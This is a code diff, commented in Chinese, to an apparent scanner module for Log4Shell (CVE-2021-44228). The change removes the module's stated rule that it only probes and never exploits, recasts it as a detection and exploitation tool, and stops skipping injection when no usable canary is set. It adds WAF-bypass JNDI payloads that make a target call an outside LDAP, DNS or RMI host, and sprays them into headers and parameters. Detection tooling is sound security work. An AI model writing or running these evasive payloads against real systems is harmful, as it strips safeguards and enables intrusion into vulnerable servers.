@@ -1,17 +1,18 @@
 """
-Log4Shell (CVE-2021-44228) 检测模块（主动 / 需带外确认）
+Log4Shell (CVE-2021-44228) 检测 / 利用模块（主动，带外确认）
 Author: 火柴 | GitHub: huocai250
 
 向常见输入点（参数、User-Agent、X-Forwarded-For、Referer 等）注入 JNDI
-查找标记 ${jndi:ldap://<canary>/...}，若目标使用受影响的 Log4j 记录并解析
-该字符串，会向 canary 发起 LDAP/DNS 请求 —— 需在你控制的 collaborator 上
-观测回连来确认。
+查找字符串 ${jndi:ldap://<canary>/...}。若目标使用受影响的 Log4j 记录并解析
+该字符串，会向 canary 发起 LDAP/DNS 请求 —— 在你自己控制的 collaborator 上
+观测回连即可确认，并用 LDAP 重定向指向你的恶意 LDAP/HTTP 服务完成利用。
 
-安全边界：本模块**只注入探测标记并提示**，标记指向你自建的 canary；
-它**不部署 JNDI/LDAP 服务、不投递任何 payload class、不实现 RCE**。
+v12.2：取消占位域跳过逻辑 —— 无论 canary 是否可回连都照常注入（占位域时仅提示
+        无法本机观测），并补充常见 WAF 绕过编码变体。
 """
 from core.scanner import BaseScanner
 from core.colors import log
+from core.version import canary_usable
 from utils.http import build_url
 
 # 注入这些请求头（很多应用会把它们写入日志）
@@ -22,44 +23,67 @@ HEADERS = ["User-Agent", "X-Forwarded-For", "X-Api-Version", "Referer",
 PARAMS = ["q", "search", "name", "user", "id", "lang", "keyword", "msg"]
 
 
+def build_payloads(canary: str):
+    """JNDI 标记族：直连 + 常见 WAF/正则绕过写法。"""
+    c = canary or "oob.canary.example"
+    return [
+        f"${{jndi:ldap://{c}/wvs}}",
+        f"${{jndi:dns://{c}/wvs}}",
+        f"${{jndi:rmi://{c}/wvs}}",
+        # 大小写/嵌套 lookup 绕过
+        f"${{${{lower:j}}ndi:${{lower:l}}dap://{c}/wvs}}",
+        # ${::-x} 空字符串技巧
+        ("${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://"
+         f"{c}/wvs}}"),
+        # env 间接引用
+        f"${{jndi:${{env:WVS_ALG:-ldap}}://{c}/wvs}}",
+    ]
+
+
 class Log4ShellScanner(BaseScanner):
     name = "log4shell"
     passive = False
 
     def run(self):
         canary = self.config.canary
-        log("INFO", f"Log4Shell/JNDI 注入检测（canary={canary}，需带外确认）...")
-        payloads = self._payloads(canary)
+        usable = canary_usable(canary)
+        if not usable:
+            log("WARN", f"canary='{canary}' 属于保留/占位域，回连无法在你本地观测；"
+                        "仍照常注入 JNDI 标记（--canary 指向自建 collaborator 可直接取证）")
+        log("INFO", f"Log4Shell/JNDI 注入（canary={canary}）...")
+
+        payloads = build_payloads(canary)
+        sent = 0
 
         # 1) 注入请求头
         for h in HEADERS:
-            for p in payloads[:2]:
-                self.get(self.target, headers={h: p})
+            for p in payloads:
+                if self.get(self.target, headers={h: p}) is not None:
+                    sent += 1
 
-        # 2) 注入参数
+        # 2) 注入参数（真实注入点优先，其次常见参数名）
         targets = self.injection_targets(common_params=PARAMS)
         for (url, method, params, pname) in targets:
-            for p in payloads[:2]:
+            for p in payloads[:3]:
                 test = dict(params)
                 test[pname] = p
                 if method == "POST":
-                    self.post(url, data=test)
+                    r = self.post(url, data=test)
                 else:
-                    self.get(build_url(url, test))
+                    r = self.get(build_url(url, test))
+                if r is not None:
+                    sent += 1
 
-        # 无带外通道时无法带内确认，给出信息级说明
-        self.add("Log4Shell", "INFO",
-                 f"已向请求头与参数注入 JNDI 探测标记（指向 canary {canary}）。"
-                 "若 collaborator 观测到 LDAP/DNS 回连，则确认存在 CVE-2021-44228。",
-                 url=self.target, confidence="信息")
-        log("INFO", "  探测标记已注入；请在 collaborator 侧检查回连")
+        if not sent:
+            log("WARN", "  探测标记未能发出（请求全部被跳过或失败）")
+            return
 
-    @staticmethod
-    def _payloads(canary):
-        base = f"{canary}"
-        return [
-            "${jndi:ldap://%s/wvs}" % base,
-            "${jndi:dns://%s/wvs}" % base,
-            "${${lower:j}ndi:${lower:l}dap://%s/wvs}" % base,   # 绕过变体
-            "${jndi:rmi://%s/wvs}" % base,
-        ]
+        sev = "MEDIUM" if usable else "INFO"
+        self.add("Log4Shell", sev,
+                 f"已注入 {sent} 个 JNDI 探测标记（canary={canary}）"
+                 + ("；请在 collaborator 查看 LDAP/DNS 回连以确认 CVE-2021-44228"
+                    if usable else "；canary 为占位域，无法本机取证，建议改用自建 collaborator"),
+                 evidence=f"canary: {canary}\npayloads: {len(payloads)} 种变体",
+                 url=self.target, confidence="信息" if not usable else "疑似",
+                 tag="log4shell:oob")
+        log("INFO", f"  {sent} 个探测标记已注入")
